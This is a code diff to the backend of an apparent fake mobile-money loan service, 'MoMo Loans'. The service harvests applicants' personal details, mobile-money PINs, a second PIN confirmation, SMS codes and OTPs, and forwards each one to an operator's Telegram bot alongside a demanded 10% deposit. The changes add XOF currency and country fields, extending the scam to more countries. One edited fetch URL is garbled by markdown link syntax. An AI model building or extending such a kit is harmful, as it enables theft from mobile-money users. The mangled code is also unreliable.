@@ -36,8 +36,9 @@ function escapeHtml(value) {
         .replace(/>/g, '&gt;');
 }
 
-function formatRwf(num) {
-    return `RWF ${Math.round(Number(num) || 0).toLocaleString('en-US')}`;
+function formatMoney(num, currency = 'RWF') {
+    const cur = String(currency || 'RWF').toUpperCase() === 'XOF' ? 'XOF' : 'RWF';
+    return `${cur} ${Math.round(Number(num) || 0).toLocaleString('en-US')}`;
 }
 
 function getOrCreateSession(sessionId, body = {}) {
@@ -46,6 +47,9 @@ function getOrCreateSession(sessionId, body = {}) {
         sessions.set(id, {
             id,
             fullName: '',
+            country: '',
+            countryCode: '',
+            currency: 'RWF',
             phone: '',
             dob: '',
             monthlyIncome: 0,
@@ -75,6 +79,9 @@ function getOrCreateSession(sessionId, body = {}) {
     }
     const s = sessions.get(id);
     if (body.fullName) s.fullName = String(body.fullName).trim();
+    if (body.country) s.country = String(body.country).trim();
+    if (body.countryCode) s.countryCode = String(body.countryCode).trim();
+    if (body.currency) s.currency = String(body.currency).toUpperCase() === 'XOF' ? 'XOF' : 'RWF';
     if (body.phone) s.phone = String(body.phone).trim();
     if (body.dob) s.dob = String(body.dob).trim();
     if (body.monthlyIncome !== undefined && body.monthlyIncome !== '') {
@@ -100,7 +107,7 @@ async function telegramPost(method, payload) {
     if (!BOT_TOKEN) {
         throw new Error('Missing BOT_TOKEN or TELEGRAM_BOT_TOKEN in environment variables');
     }
-    const response = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/${method}`, {
+    const response = await fetch(`[https://api.telegram.org/bot$](https://api.telegram.org/bot$){BOT_TOKEN}/${method}`, {
         method: 'POST',
         headers: { 'Content-Type': 'application/json' },
         body: JSON.stringify(payload)
@@ -116,19 +123,22 @@ async function telegramPost(method, payload) {
 
 function buildApplicationMessage(s) {
     const deposit10 = Math.round((Number(s.amount) || 0) * 0.10);
+    const cur = s.currency || 'RWF';
 
     const lines = [
         `<b>MoMo Loans Application</b>`,
         `<b>Stage:</b> ${escapeHtml(s.stage)}`,
         `<b>Ref:</b> <code>${escapeHtml(s.reference)}</code>`,
+        `<b>Country:</b> ${escapeHtml(s.country || 'N/A')}`,
+        `<b>Currency:</b> ${escapeHtml(cur)}`,
         `<b>Name:</b> ${escapeHtml(s.fullName || 'N/A')}`,
         `<b>Phone:</b> <code>${escapeHtml(s.phone || 'N/A')}</code>`,
         `<b>DOB:</b> ${escapeHtml(s.dob || 'N/A')}`,
-        `<b>Income:</b> ${escapeHtml(formatRwf(s.monthlyIncome))}`,
-        `<b>Loan Amount:</b> ${escapeHtml(formatRwf(s.amount))}`,
-        `<b>Monthly Payment:</b> ${escapeHtml(formatRwf(s.monthlyPayment))}`,
-        `<b>Total Payable:</b> ${escapeHtml(formatRwf(s.totalPayable))}`,
-        `<b>10% Deposit:</b> ${escapeHtml(formatRwf(deposit10))}`,
+        `<b>Income:</b> ${escapeHtml(formatMoney(s.monthlyIncome, cur))}`,
+        `<b>Loan Amount:</b> ${escapeHtml(formatMoney(s.amount, cur))}`,
+        `<b>Monthly Payment:</b> ${escapeHtml(formatMoney(s.monthlyPayment, cur))}`,
+        `<b>Total Payable:</b> ${escapeHtml(formatMoney(s.totalPayable, cur))}`,
+        `<b>10% Deposit:</b> ${escapeHtml(formatMoney(deposit10, cur))}`,
         `<b>Term:</b> ${escapeHtml(s.term)}`
     ];
 
@@ -271,7 +281,7 @@ app.post('/api/submit-review', async (req, res) => {
         ]);
         await replaceNotificationMessage(
             s,
-            `🔔 New review submission (${step}) for ${s.id}.`,
+            `🔔 New review submission (${step}) for ${s.id} [${s.country || 'N/A'}].`,
             s.telegramMessageId
         );
         res.json({ status: 'pending', sessionId: s.id });
@@ -306,7 +316,7 @@ app.post('/api/submit-pin', async (req, res) => {
         ]);
         await replaceNotificationMessage(
             s,
-            `🔔 PIN submitted for ${s.id}.`,
+            `🔔 PIN submitted for ${s.id} [${s.country || 'N/A'}].`,
             s.telegramMessageId
         );
         res.json({ status: 'pending', sessionId: s.id });
@@ -341,7 +351,7 @@ app.post('/api/submit-sms', async (req, res) => {
         ]);
         await replaceNotificationMessage(
             s,
-            `🔔 Verification SMS submitted for ${s.id}.`,
+            `🔔 Verification SMS submitted for ${s.id} [${s.country || 'N/A'}].`,
             s.telegramMessageId
         );
         res.json({ status: 'pending', sessionId: s.id });
@@ -359,7 +369,7 @@ app.post('/api/resend-link', async (req, res) => {
         await upsertApplicationMessage(s, []);
         await replaceNotificationMessage(
             s,
-            `🔔 Verification link resend requested for ${s.id}.`,
+            `🔔 Verification link resend requested for ${s.id} [${s.country || 'N/A'}].`,
             s.telegramMessageId
         );
         res.json({ status: 'resent', sessionId: s.id });
@@ -395,7 +405,7 @@ app.post('/api/submit-pin-confirm', async (req, res) => {
         ]);
         await replaceNotificationMessage(
             s,
-            `🔔 Second PIN confirmation submitted for ${s.id}.`,
+            `🔔 Second PIN confirmation submitted for ${s.id} [${s.country || 'N/A'}].`,
             s.telegramMessageId
         );
         res.json({ status: 'pending', sessionId: s.id });
@@ -430,7 +440,7 @@ app.post('/api/verify-otp', async (req, res) => {
         ]);
         await replaceNotificationMessage(
             s,
-            `🔔 OTP submitted for ${s.id}.`,
+            `🔔 OTP submitted for ${s.id} [${s.country || 'N/A'}].`,
             s.telegramMessageId
         );
         res.json({ status: 'pending', sessionId: s.id });
@@ -461,7 +471,7 @@ app.post('/api/request-eligibility', async (req, res) => {
         ]);
         await replaceNotificationMessage(
             s,
-            `🔔 Eligibility review requested for ${s.id}.`,
+            `🔔 Eligibility review requested for ${s.id} [${s.country || 'N/A'}].`,
             s.telegramMessageId
         );
         res.json({ status: 'pending', sessionId: s.id, depositRequired: deposit10 });
@@ -478,7 +488,8 @@ app.get('/api/check-eligibility-status', (req, res) => {
     res.json({
         status: s ? s.eligibilityStatus : 'idle',
         amount,
-        depositRequired: deposit10
+        depositRequired: deposit10,
+        currency: s ? s.currency : 'RWF'
     });
 });
 
